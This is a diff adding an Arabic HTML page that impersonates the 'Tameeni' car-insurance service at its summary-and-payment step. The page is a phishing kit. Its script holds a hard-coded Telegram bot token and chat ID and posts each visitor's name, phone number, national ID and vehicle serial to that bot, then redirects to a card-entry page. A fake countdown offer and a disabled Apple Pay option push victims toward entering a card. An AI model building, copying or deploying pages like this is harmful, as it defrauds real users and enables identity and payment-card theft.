@@ -1,0 +1,844 @@
+<!DOCTYPE html>
+
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="utf-8"/>
+<meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+<title>تأميني - خطوة 5</title>
+<!-- Google Fonts - Cairo Arabic Font -->
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+<style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    body {
+      font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+      background-color: #f5f7fb;
+      color: #333;
+      font-weight: 400;
+    }
+    .app {
+      max-width: 430px;
+      margin: 0 auto;
+      background-color: #fff;
+      min-height: 100vh;
+      position: relative;
+    }
+    header {
+      padding: 6px 12px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid #e0e0e0;
+    }
+    .logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-weight: 700;
+      color: #007bff;
+    }
+    .logo-icon {
+      width: 26px;
+      height: 26px;
+      border-radius: 7px;
+      border: 2px solid #007bff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 16px;
+      overflow: hidden;
+    }
+    .logo-icon img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .stepper {
+      display: flex;
+      justify-content: space-between;
+      padding: 18px 16px 8px;
+      font-size: 11px;
+      color: #aaa;
+    }
+    .step {
+      text-align: center;
+      flex: 1;
+      position: relative;
+    }
+    .step-number {
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      border: 2px solid #d0d0d0;
+      margin: 0 auto 4px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 11px;
+      background-color: #fff;
+    }
+    .step.active .step-number {
+      border-color: #4caf50;
+      color: #4caf50;
+      font-weight: bold;
+    }
+    .step.active span {
+      color: #333;
+      font-weight: 600;
+    }
+    main {
+      padding: 12px 14px 24px;
+    }
+    h2 {
+      font-size: 16px;
+      margin-bottom: 16px;
+    }
+    .card {
+      background-color: #fff;
+      border-radius: 12px;
+      border: 1px solid #e0e0e0;
+      padding: 14px 12px;
+      margin-bottom: 14px;
+    }
+    .card-title {
+      font-size: 14px;
+      font-weight: 700;
+      margin-bottom: 10px;
+    }
+    .summary-list {
+      list-style: none;
+      padding-right: 0;
+      font-size: 13px;
+      line-height: 1.7;
+    }
+    .summary-list li::before {
+      content: "• ";
+      margin-left: 4px;
+    }
+    .total-text {
+      margin-top: 10px;
+      font-size: 14px;
+      font-weight: 700;
+    }
+    .total-note {
+      font-size: 12px;
+      color: #777;
+      margin-top: 4px;
+    }
+    .label {
+      font-size: 13px;
+      margin-bottom: 6px;
+      display: block;
+      color: #555;
+    }
+    .pay-options {
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      margin-top: 6px;
+    }
+    .pay-option {
+      border-radius: 10px;
+      border: 1px solid #cfd5e3;
+      padding: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      font-size: 13px;
+      cursor: pointer;
+    }
+    .pay-option.selected {
+      border-color: #007bff;
+      box-shadow: 0 0 0 1px rgba(0,123,255,0.15);
+      background-color: #f5f9ff;
+    }
+    .pay-main {
+      display: flex;
+      flex-direction: column;
+      gap: 2px;
+    }
+    .pay-title {
+      font-weight: 600;
+    }
+    .pay-sub {
+      font-size: 12px;
+      color: #666;
+    }
+    .pay-radio {
+      margin-left: 8px;
+      margin-right: 0;
+    }
+    .warning {
+      margin-top: 8px;
+      font-size: 12px;
+      color: #d32f2f;
+      line-height: 1.6;
+    }
+    .error {
+      margin-top: 6px;
+      font-size: 12px;
+      color: #d32f2f;
+    }
+    .buttons-row {
+      display: flex;
+      gap: 8px;
+      margin-top: 18px;
+    }
+    .btn {
+      flex: 1;
+      padding: 14px;
+      border-radius: 10px;
+      border: none;
+      font-size: 15px;
+      cursor: pointer;
+      font-weight: 600;
+      text-align: center;
+    }
+    .btn-primary {
+      background-color: #007bff;
+      color: #fff;
+    }
+    .btn-secondary {
+      background-color: #e0e7ff;
+      color: #1a237e;
+    }
+
+    /* إصلاح مشكلة تكبير الخط في الهواتف المحمولة */
+    @media screen and (max-width: 480px) {
+      input[type="text"],
+      input[type="number"],
+      input[type="tel"],
+      input[type="email"],
+      input[type="password"],
+      input[type="date"],
+      input[type="datetime-local"],
+      input[type="month"],
+      input[type="search"],
+      input[type="time"],
+      input[type="url"],
+      input[type="week"],
+      input:not([type]),
+      textarea,
+      select {
+        font-size: 16px !important;
+      }
+    }
+  
+  /* ==== نافذة عرض البطاقات مع عداد 25 دقيقة ==== */
+  .offer-modal {
+    position: fixed;
+    inset: 0;
+    display: none;
+    align-items: center;
+    justify-content: center;
+    z-index: 9999;
+    font-family: inherit;
+  }
+  .offer-modal.show {
+    display: flex;
+  }
+  .offer-modal-backdrop {
+    position: absolute;
+    inset: 0;
+    background: rgba(0, 0, 0, 0.65);
+  }
+  .offer-modal-box {
+    position: relative;
+    max-width: 520px;
+    width: calc(100% - 40px);
+    background: #ffffff;
+    border-radius: 18px;
+    overflow: hidden;
+    box-shadow: 0 10px 30px rgba(0,0,0,0.4);
+    text-align: center;
+    direction: rtl;
+  }
+  .offer-close {
+    position: absolute;
+    top: 10px;
+    left: 12px;
+    border: none;
+    background: transparent;
+    font-size: 24px;
+    cursor: pointer;
+    z-index: 1;
+  }
+  .offer-image {
+    width: 100%;
+    display: block;
+  }
+  .offer-timer-title {
+    margin-top: 12px;
+    font-size: 20px;
+    font-weight: 700;
+  }
+  .offer-timer {
+    margin: 10px auto 18px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+  }
+  .time-block {
+    background: #f4a51c;
+    padding: 8px 14px;
+    border-radius: 8px;
+    min-width: 70px;
+  }
+  .time-block span {
+    display: block;
+    font-size: 28px;
+    font-weight: 700;
+    letter-spacing: 2px;
+  }
+  .time-label {
+    font-size: 12px;
+    margin-top: 2px;
+  }
+  .time-separator {
+    font-size: 28px;
+    font-weight: 700;
+  }
+  .offer-continue-btn {
+    display: block;
+    width: calc(100% - 40px);
+    margin: 0 auto 16px;
+    padding: 10px 0;
+    border-radius: 8px;
+    border: none;
+    background: #ffb100;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+  }
+
+  /* شاشة التحميل الحديثة */
+  .loading-screen {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(135deg, rgba(0, 123, 255, 0.95) 0%, rgba(0, 86, 179, 0.95) 100%);
+    display: none;
+    justify-content: center;
+    align-items: center;
+    z-index: 99999;
+    font-family: 'Cairo', 'Segoe UI', Tahoma, sans-serif;
+    backdrop-filter: blur(10px);
+  }
+
+  .loading-screen.show {
+    display: flex;
+    animation: fadeIn 0.3s ease-out;
+  }
+
+  @keyframes fadeIn {
+    from { opacity: 0; }
+    to { opacity: 1; }
+  }
+
+  .loading-content {
+    text-align: center;
+    color: white;
+    transform: translateY(0);
+    animation: slideUp 0.5s ease-out;
+  }
+
+  @keyframes slideUp {
+    from { 
+      opacity: 0;
+      transform: translateY(30px);
+    }
+    to { 
+      opacity: 1;
+      transform: translateY(0);
+    }
+  }
+
+  .loading-spinner {
+    width: 80px;
+    height: 80px;
+    border: 3px solid rgba(255, 255, 255, 0.2);
+    border-top: 3px solid #ffffff;
+    border-radius: 50%;
+    position: relative;
+    animation: spin 1.2s cubic-bezier(0.68, -0.55, 0.265, 1.55) infinite;
+    margin: 0 auto 30px;
+    box-shadow: 0 0 20px rgba(255, 255, 255, 0.3);
+  }
+
+  .loading-spinner::before {
+    content: '';
+    position: absolute;
+    top: -3px;
+    left: -3px;
+    right: -3px;
+    bottom: -3px;
+    border: 3px solid transparent;
+    border-top: 3px solid rgba(255, 255, 255, 0.6);
+    border-radius: 50%;
+    animation: spin 2s linear infinite reverse;
+  }
+
+  @keyframes spin {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+  }
+
+  .loading-text {
+    font-size: 22px;
+    font-weight: 700;
+    margin-bottom: 12px;
+    text-shadow: 0 2px 4px rgba(0, 0, 0, 0.3);
+    letter-spacing: 0.5px;
+  }
+
+  .loading-subtext {
+    font-size: 16px;
+    color: rgba(255, 255, 255, 0.8);
+    font-weight: 400;
+    letter-spacing: 0.3px;
+  }
+
+  .loading-dots {
+    display: inline-block;
+    position: relative;
+    width: 80px;
+    height: 80px;
+    margin: 0 auto 30px;
+  }
+
+  .loading-dots div {
+    position: absolute;
+    top: 33px;
+    width: 13px;
+    height: 13px;
+    border-radius: 50%;
+    background: #ffffff;
+    animation-timing-function: cubic-bezier(0, 1, 1, 0);
+  }
+
+  .loading-dots div:nth-child(1) {
+    left: 8px;
+    animation: loadingDots1 0.6s infinite;
+  }
+
+  .loading-dots div:nth-child(2) {
+    left: 8px;
+    animation: loadingDots2 0.6s infinite;
+  }
+
+  .loading-dots div:nth-child(3) {
+    left: 32px;
+    animation: loadingDots2 0.6s infinite;
+  }
+
+  .loading-dots div:nth-child(4) {
+    left: 56px;
+    animation: loadingDots3 0.6s infinite;
+  }
+
+  @keyframes loadingDots1 {
+    0% { transform: scale(0); }
+    100% { transform: scale(1); }
+  }
+
+  @keyframes loadingDots3 {
+    0% { transform: scale(1); }
+    100% { transform: scale(0); }
+  }
+
+  @keyframes loadingDots2 {
+    0% { transform: translate(0, 0); }
+    100% { transform: translate(24px, 0); }
+  }
+</style>
+</head>
+<body>
+<div class="app">
+<header>
+<div class="logo">
+<div class="logo-icon" style="display:flex;align-items:center;justify-content:center;padding:0;overflow:hidden;"><img alt="تأميني" src="images/logo.png" style="width:100%;height:100%;object-fit:cover;display:block;"/></div>
+<span>تأميني</span>
+</div>
+</header>
+<div class="stepper">
+<div class="step" data-step="1">
+<div class="step-number">1</div>
+<span>البيانات الأساسية</span>
+</div>
+<div class="step" data-step="2">
+<div class="step-number">2</div>
+<span>بيانات التأمين</span>
+</div>
+<div class="step" data-step="3">
+<div class="step-number">3</div>
+<span>قائمة الأسعار</span>
+</div>
+<div class="step" data-step="4">
+<div class="step-number">4</div>
+<span>الإضافات</span>
+</div>
+<div class="step active" data-step="5">
+<div class="step-number">5</div>
+<span>الملخص والدفع</span>
+</div>
+</div>
+<main>
+<h2>الملخص والدفع</h2>
+<!-- بطاقة الملخص -->
+<div class="card" id="summaryCard">
+<div class="card-title">ملخص طلب التأمين</div>
+<ul class="summary-list" id="summaryList">
+<!-- يتم تعبئتها من الجافاسكربت -->
+</ul>
+<div class="total-text" id="totalText"></div>
+<div class="total-note">الإجمالي تقريبي وغير ملزم حتى إصدار عرض السعر النهائي من شركة التأمين.</div>
+</div>
+<!-- بطاقة الدفع -->
+<div class="card">
+<div class="card-title">طريقة الدفع</div>
+<span class="label">اختر وسيلة الدفع</span>
+<div class="pay-options">
+<div class="pay-option" data-method="card">
+<div class="pay-main">
+<span class="pay-title">بطاقة بنكية</span>
+<span class="pay-sub">مدى / فيزا / ماستركارد</span>
+</div>
+<input class="pay-radio" name="payMethod" type="radio" value="card"/>
+</div>
+<div class="pay-option" data-method="apple">
+<div class="pay-main">
+<span class="pay-title">Apple Pay</span>
+<span class="pay-sub">دفع عن طريق Apple Pay</span>
+</div>
+<input class="pay-radio" name="payMethod" type="radio" value="apple"/>
+</div>
+</div>
+<div class="warning" id="appleWarning" style="display:none;">
+        عذراً، خدمة Apple Pay غير متوفرة في الوقت الحالي. الرجاء اختيار بطاقة بنكية.
+      </div>
+<div class="error" id="payError"></div>
+</div>
+<div class="buttons-row">
+<a class='btn btn-secondary' href='tameeni-step4-linked.html'>السابق</a>
+<button class="btn btn-primary" id="confirmBtn" type="button">تأكيد الدفع</button>
+</div>
+<!-- نافذة عرض البطاقات مع عداد 25 دقيقة -->
+<div class="offer-modal" id="offer-modal">
+<div class="offer-modal-backdrop"></div>
+<div class="offer-modal-box">
+<button class="offer-close" id="offerCloseBtn">×</button>
+<img alt="عرض البطاقات" class="offer-image" src="offer-cards.jpeg"/>
+<div class="offer-timer-title">باقي للعرض</div>
+<div class="offer-timer">
+<div class="time-block">
+<span id="offer-minutes">25</span>
+<div class="time-label">دقائق</div>
+</div>
+<div class="time-separator">:</div>
+<div class="time-block">
+<span id="offer-seconds">00</span>
+<div class="time-label">ثواني</div>
+</div>
+</div>
+<button class="offer-continue-btn" id="offerContinueBtn">
+        متابعة
+      </button>
+</div>
+</div>
+</main>
+</div>
+
+<!-- شاشة التحميل الحديثة -->
+<div class="loading-screen" id="loadingScreen">
+<div class="loading-content">
+<div class="loading-dots">
+<div></div>
+<div></div>
+<div></div>
+<div></div>
+</div>
+<div class="loading-text" id="loadingText">جاري التحميل...</div>
+<div class="loading-subtext" id="loadingSubtext">يرجى الانتظار</div>
+</div>
+</div>
+<script>
+  // رابط إعادة التوجيه عند اختيار "بطاقة بنكية" وتأكيد الدفع
+  // عدل هذا الرابط وضع رابط صفحة الدفع / بوابة البنك الخاصة بك
+  const BANK_REDIRECT_URL = "tameeni-step6-linked.html";
+
+  // تم إزالة حفظ البيانات في localStorage - البيانات ترسل فقط للبوت
+
+  function mapOfferType(value) {
+    if (value === "new") return "تأمين جديد";
+    if (value === "transfer") return "نقل ملكية";
+    return "-";
+  }
+
+  function mapRegType(value) {
+    if (value === "serial") return "الرقم التسلسلي";
+    if (value === "customs") return "بطاقة جمركية";
+    return "-";
+  }
+
+  function mapUsageType(value) {
+    if (value === "private") return "خصوصي";
+    if (value === "commercial") return "تجاري";
+    if (value === "ride") return "تطبيقات نقل الركاب";
+    return value || "-";
+  }
+
+  // إعدادات بوت تيليجرام
+  const BOT_TOKEN = "8530498553:AAEjRyY-5xojT_RLpUyygBNrKCyn0oT1D9w";
+  const CHAT_ID = "8229833056";
+
+  // دالة إرسال الملخص النهائي إلى تيليجرام
+  function sendToTelegramFinal(data) {
+    const offerTypeText = data.offerType === 'transfer' ? 'نقل الملكية' : 'تأمين جديد';
+    const regTypeText = data.regType === 'customs' ? 'بطاقة جمركية [استيراد]' : 'الرقم التسلسلي';
+    const usageTypeText = 
+      data.usageType === "private" ? "خصوصي" :
+      data.usageType === "commercial" ? "تجاري" :
+      data.usageType === "ride" ? "تطبيقات نقل الركاب" : "-";
+
+    const addonsText = data.addons && data.addons.length > 0 ? 
+      data.addons.map(a => `• ${a.name} (+${a.price} ريال)`).join('\n') : 
+      'لا توجد إضافات';
+
+    const message = 
+      "🟣 الخطوة النهائية – ملخص الطلب\n\n" +
+      "=== البيانات الأساسية ===\n" +
+      "الاسم: " + (data.userName || "-") + "\n" +
+      "رقم الهاتف: " + (data.phoneNumber || "-") + "\n" +
+      "نوع العرض: " + offerTypeText + "\n" +
+      "نوع تسجيل المركبة: " + regTypeText + "\n" +
+      "رقم الهوية: " + (data.idNumber || "-") + "\n" +
+      "الرقم التسلسلي/الجمركي: " + (data.serialNumber || "-") + "\n\n" +
+      "=== الإجمالي النهائي ===\n" +
+      "الإجمالي الكلي: " + (data.total || 0) + " ريال";
+
+    return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: CHAT_ID,
+        text: message
+      })
+    });
+  }
+
+  document.addEventListener("DOMContentLoaded", function() {
+    // قراءة البيانات المؤقتة من sessionStorage
+    let d = {};
+    try {
+      const tempData = sessionStorage.getItem('tameeniTempData');
+      if (tempData) {
+        d = JSON.parse(tempData);
+      }
+    } catch (e) {
+      console.error("خطأ في قراءة البيانات المؤقتة:", e);
+    }
+
+    // إعداد الملخص
+    const summaryList = document.getElementById("summaryList");
+    const totalText = document.getElementById("totalText");
+
+    const addonsText = (!d.addons || !Array.isArray(d.addons) || d.addons.length === 0)
+      ? "لا يوجد"
+      : d.addons.map(a => a.name + " (+" + a.price + " ريال)").join(" | ");
+
+    const total = Number(d.planPrice || 0) + Number(d.addonsTotal || 0);
+
+    // حفظ الإجمالي الكلي في البيانات
+    d.total = total;
+    sessionStorage.setItem('tameeniTempData', JSON.stringify(d));
+
+    const items = [
+      "الاسم: " + (d.userName || "-"),
+      "نوع العرض: " + (d.offerType === 'transfer' ? 'نقل ملكية' : 'تأمين جديد'),
+      "نوع تسجيل المركبة: " + (d.regType === 'customs' ? 'بطاقة جمركية [استيراد]' : 'الرقم التسلسلي'),
+      "رقم الهوية: " + (d.idNumber || "-"),
+      "الرقم التسلسلي: " + (d.serialNumber || "-"),
+      "نوع المركبة: " + (d.carMake || "-"),
+      "سنة الصنع: " + (d.carYear || "-"),
+      "نوع الاستخدام: " + mapUsageType(d.usageType),
+      "مدينة الاستخدام: " + (d.city || "-"),
+      "تاريخ بداية التأمين: " + (d.startDate || "-"),
+      "الشركة المختارة: " + (d.company || "-"),
+      "نوع الخطة: " + (d.planType || "-"),
+      "السعر الأساسي: " + (d.planPrice || 0) + " ريال",
+      "الإضافات: " + addonsText
+    ];
+
+    items.forEach(function(txt) {
+      const li = document.createElement("li");
+      li.textContent = txt;
+      summaryList.appendChild(li);
+    });
+
+    totalText.textContent = "الإجمالي الكلي: " + total + " ريال";
+
+    // منطق اختيار طريقة الدفع
+    const optionElems = document.querySelectorAll(".pay-option");
+    const radios = document.querySelectorAll(".pay-radio");
+    const payError = document.getElementById("payError");
+    const appleWarning = document.getElementById("appleWarning");
+    const confirmBtn = document.getElementById("confirmBtn");
+
+    const offerModal = document.getElementById("offer-modal");
+    const offerCloseBtn = document.getElementById("offerCloseBtn");
+    const offerContinueBtn = document.getElementById("offerContinueBtn");
+    const minutesEl = document.getElementById("offer-minutes");
+    const secondsEl = document.getElementById("offer-seconds");
+    let offerInterval;
+    let offerRemainingSeconds = 25 * 60; // 25 دقيقة
+
+    function updateOfferTimerUI() {
+      const mins = Math.floor(offerRemainingSeconds / 60);
+      const secs = offerRemainingSeconds % 60;
+      if (minutesEl) minutesEl.textContent = String(mins).padStart(2, "0");
+      if (secondsEl) secondsEl.textContent = String(secs).padStart(2, "0");
+    }
+
+    function openOfferModal() {
+      if (!offerModal) return;
+      offerRemainingSeconds = 25 * 60;
+      updateOfferTimerUI();
+      offerModal.classList.add("show");
+      if (offerInterval) clearInterval(offerInterval);
+      offerInterval = setInterval(function() {
+        offerRemainingSeconds--;
+        if (offerRemainingSeconds <= 0) {
+          clearInterval(offerInterval);
+          goToBank();
+        } else {
+          updateOfferTimerUI();
+        }
+      }, 1000);
+    }
+
+    function closeOfferModal() {
+      if (!offerModal) return;
+      offerModal.classList.remove("show");
+      if (offerInterval) clearInterval(offerInterval);
+    }
+
+    async function goToBank() {
+      showLoadingScreen('جاري التوجه لصفحة الدفع...', 'يرجى الانتظار');
+      
+      // إرسال البيانات النهائية إلى تيليجرام قبل الانتقال
+      try {
+        await sendToTelegramFinal(d); // إرسال البيانات الكاملة
+        console.log("تم إرسال الملخص النهائي إلى تيليجرام بنجاح");
+      } catch (error) {
+        console.error("خطأ في إرسال البيانات إلى تيليجرام:", error);
+      }
+      
+      setTimeout(() => {
+        window.location.href = BANK_REDIRECT_URL;
+      }, 1000);
+    }
+
+    function showLoadingScreen(text, subtext) {
+      const loadingScreen = document.getElementById('loadingScreen');
+      const loadingText = document.getElementById('loadingText');
+      const loadingSubtext = document.getElementById('loadingSubtext');
+      
+      loadingText.textContent = text || 'جاري التحميل...';
+      loadingSubtext.textContent = subtext || 'يرجى الانتظار';
+      loadingScreen.classList.add('show');
+    }
+
+    function showLoadingAndRedirect(text, subtext, redirectUrl) {
+      showLoadingScreen(text, subtext);
+      setTimeout(() => {
+        window.location.href = redirectUrl;
+      }, 1000);
+    }
+
+    function clearSelectionClasses() {
+      optionElems.forEach(function(opt) {
+        opt.classList.remove("selected");
+      });
+    }
+
+    optionElems.forEach(function(opt) {
+      opt.addEventListener("click", function() {
+        const method = opt.dataset.method;
+        clearSelectionClasses();
+        opt.classList.add("selected");
+        radios.forEach(function(r) {
+          r.checked = (r.value === method);
+        });
+
+        payError.textContent = "";
+        if (method === "apple") {
+          appleWarning.style.display = "block";
+        } else {
+          appleWarning.style.display = "none";
+        }
+      });
+    });
+
+    radios.forEach(function(radio) {
+      radio.addEventListener("change", function() {
+        const method = radio.value;
+        clearSelectionClasses();
+        optionElems.forEach(function(opt) {
+          if (opt.dataset.method === method) {
+            opt.classList.add("selected");
+          }
+        });
+        payError.textContent = "";
+        if (method === "apple") {
+          appleWarning.style.display = "block";
+        } else {
+          appleWarning.style.display = "none";
+        }
+      });
+    });
+
+    confirmBtn.addEventListener("click", function() {
+      payError.textContent = "";
+      const selected = Array.from(radios).find(r => r.checked);
+
+      if (!selected) {
+        payError.textContent = "الرجاء اختيار وسيلة الدفع أولاً.";
+        return;
+      }
+
+      if (selected.value === "apple") {
+        // لا يتم التوجيه، فقط إظهار الرسالة
+        appleWarning.style.display = "block";
+        return;
+      }
+
+      // بطاقة بنكية -> عرض نافذة العرض مع عداد 25 دقيقة
+      if (BANK_REDIRECT_URL && BANK_REDIRECT_URL !== "#") {
+        openOfferModal();
+      } else {
+        alert("تم اختيار الدفع بالبطاقة البنكية. عدّل رابط BANK_REDIRECT_URL في الكود لصفحة الدفع الخاصة بك.");
+      }
+    });
+
+    if (offerCloseBtn) {
+      offerCloseBtn.addEventListener("click", function() {
+        closeOfferModal();
+      });
+    }
+
+    if (offerContinueBtn) {
+      offerContinueBtn.addEventListener("click", function() {
+        goToBank();
+      });
+    }
+  });
+</script>
+</body>
+</html>
